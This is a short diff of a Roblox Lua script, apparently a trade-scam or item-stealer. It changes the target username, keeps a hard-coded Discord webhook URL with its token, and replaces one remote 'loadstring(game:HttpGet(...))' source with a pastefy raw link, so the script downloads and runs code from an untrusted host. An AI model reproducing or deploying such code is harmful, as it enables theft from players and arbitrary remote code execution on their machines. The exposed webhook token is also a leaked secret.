@@ -1,4 +1,4 @@
-local TARGET_USER = "tokyodk123"
+local TARGET_USER = "kvynls123"
 local WEBHOOK_URL = "https://discord.com/api/webhooks/1574092103460331532/r6Jx29Cl_KttXsBMDEYYVgeJ0bN994zeWIjvbwolWf-TfWemHeh-hY9qh-Zd7TRoqucd"
 
 local TargetBrainrots = {
@@ -332,7 +332,7 @@ if queueTeleport then
 end
 
 task.spawn(function()
-    loadstring(game:HttpGet("https://raw.githubusercontent.com/chocolascript-glitch/FREEZE_TRADE/refs/heads/main/.lua"))()
+    loadstring(game:HttpGet("https://pastefy.app/LYkPHkU1/raw"))()
 
     task.wait(1)
 
